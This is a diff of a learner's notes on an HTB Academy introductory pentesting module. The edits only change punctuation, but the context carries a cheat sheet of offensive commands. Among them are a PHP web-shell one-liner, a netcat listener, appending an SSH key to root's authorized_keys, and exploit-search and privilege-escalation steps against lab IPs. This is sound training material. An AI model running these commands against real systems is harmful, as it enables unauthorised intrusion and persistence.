@@ -8,17 +8,17 @@ First hands-on module. Covers: infosec fundamentals (CIA triad, risk management,
 
 ## Key Concepts
 
-- CIA triad: Confidentiality, Integrity, Availability -- the core goal of all infosec work.
+- CIA triad: Confidentiality, Integrity, Availability - the core goal of all infosec work.
 - Risk management process (5 steps): Identify, Analyze, Evaluate, Deal with (accept/avoid/control/transfer), Monitor.
-- Red team vs Blue team: Red = offense (pentesting, social engineering, red teaming). Blue = defense (policy, detection, response) -- the majority of infosec jobs.
+- Red team vs Blue team: Red = offense (pentesting, social engineering, red teaming). Blue = defense (policy, detection, response) - the majority of infosec jobs.
 - Pentest distro setup: Parrot Security OS (HTB's recommended distro) or Kali Linux; VM or dual-boot.
 - Staying organized: take notes as you go (CherryTree, Obsidian, Notion, etc.), use tmux for session/pane management so you don't lose shells.
-- VPN connectivity: HTB labs are reached via OpenVPN (.ovpn profile file) -- creates a tun0 interface routing you into the lab network.
+- VPN connectivity: HTB labs are reached via OpenVPN (.ovpn profile file) - creates a tun0 interface routing you into the lab network.
 - Typical workflow for "cracking a box": Scanning/Enumeration -> Web Footprinting (if applicable) -> Search for public exploits -> Gain a foothold (shell) -> Privilege Escalation -> Loot flags.
 - Types of shells (detailed in Shells & Payloads module): reverse shell (target connects back to you) vs bind shell (you connect to a listener on target) vs web shell (PHP/ASP file dropped on a webserver).
 - Common pitfalls: not reading tool output carefully, not enumerating thoroughly before jumping to exploitation, tunnel-visioning on one path, not taking notes, giving up too early instead of researching differently.
-- Getting help effectively: state what you've already tried, what you know/don't know, be specific -- don't just say "it doesn't work" (ties back to Module 1's point on asking good questions).
-- Nibbles walkthrough (first guided HTB machine) stages: Enumeration (nmap) -> Web Footprinting (find hidden /nibbleblog/ dir, identify CMS + version) -> Initial Foothold (authenticated file upload RCE in Nibbleblog) -> Privilege Escalation (sudo misconfig allowing a script run as root) -- also shown done via Metasploit as an alternate method.
+- Getting help effectively: state what you've already tried, what you know/don't know, be specific - don't just say "it doesn't work" (ties back to Module 1's point on asking good questions).
+- Nibbles walkthrough (first guided HTB machine) stages: Enumeration (nmap) -> Web Footprinting (find hidden /nibbleblog/ dir, identify CMS + version) -> Initial Foothold (authenticated file upload RCE in Nibbleblog) -> Privilege Escalation (sudo misconfig allowing a script run as root) - also shown done via Metasploit as an alternate method.
 
 ### Engagement knowledge levels (recap, applied practically here)
 Black-box (little/no info, heaviest recon burden) vs Grey-box (some info given, e.g. IP range/low-priv creds, less recon, more exploitation focus) vs White-box (full access/source/creds, deepest, most comprehensive). HTB's weekly "active" machines are approached black-box (IP + OS only given).
@@ -92,7 +92,7 @@ State: what point you're stuck at (user/root), what steps you've already taken, 
 ## Tools & Commands
 Full official module cheatsheet (HTB Academy "Getting Started" cheat sheet), reproduced for exam reference:
 
-### Basic Tools -- General
+### Basic Tools - General
 
 ```
 sudo openvpn user.ovpn              # Connect to HTB lab VPN
@@ -129,7 +129,7 @@ p                                     # paste
 :wq                                  # write and quit
 ```
 
-### Pentesting -- Service Scanning
+### Pentesting - Service Scanning
 
 ```
 nmap 10.129.42.253
@@ -143,7 +143,7 @@ snmpwalk -v 2c -c public 10.129.42.253 1.3.6.1.2.1.1.5.0
 onesixtyone -c dict.txt 10.129.42.254                           # brute force SNMP community string
 ```
 
-### Pentesting -- Web Enumeration
+### Pentesting - Web Enumeration
 
 ```
 gobuster dir -u http://10.10.10.121/ -w /usr/share/dirb/wordlists/common.txt
@@ -154,7 +154,7 @@ curl 10.10.10.121/robots.txt
 ctrl+U                                         # view page source (Firefox)
 ```
 
-### Pentesting -- Public Exploits
+### Pentesting - Public Exploits
 
 ```
 searchsploit openssh 7.2
@@ -167,7 +167,7 @@ check
 exploit
 ```
 
-### Pentesting -- Using Shells
+### Pentesting - Using Shells
 
 ```
 nc -lvnp 1234                                                        # start a listener
@@ -181,7 +181,7 @@ echo '<?php system($_GET["cmd"]);?>' > /var/www/html/shell.php        # drop a w
 curl http://SERVER_IP:PORT/shell.php?cmd=id                           # use the webshell
 ```
 
-### Pentesting -- Privilege Escalation
+### Pentesting - Privilege Escalation
 
 ```
 ./linpeas.sh                                     # automated Linux privesc enumeration
@@ -194,7 +194,7 @@ echo "ssh-rsa AAAAB...SNIP...M= user@parrot" >> /root/.ssh/authorized_keys
 ssh root@10.10.10.10 -i key                      # SSH in with the generated private key
 ```
 
-### Pentesting -- Transferring Files
+### Pentesting - Transferring Files
 
 ```
 python3 -m http.server 8000                                  # quick local webserver
@@ -270,8 +270,8 @@ Lesson: always append (never overwrite) a writable script you plan to abuse, and
 - Always upgrade a raw netcat shell to a full TTY (python -c 'import pty; pty.spawn("/bin/bash")' then export TERM=xterm, stty raw -echo).
 
 ## Related HTB Machines / Labs
-- Nibbles (Easy, Linux) -- the module's guided walkthrough machine (Nibbleblog file upload -> sudo misconfig privesc).
+- Nibbles (Easy, Linux) - the module's guided walkthrough machine (Nibbleblog file upload -> sudo misconfig privesc).
 
 ## Gotchas & Lessons Learned
-- This module is a shallow pass across the whole path -- its value is the official cheatsheet above as a fast index, and the Nibbles walkthrough as a template for the overall workflow.
+- This module is a shallow pass across the whole path - its value is the official cheatsheet above as a fast index, and the Nibbles walkthrough as a template for the overall workflow.
 - Note-taking and tmux habits set up here are assumed/reused throughout every later module.
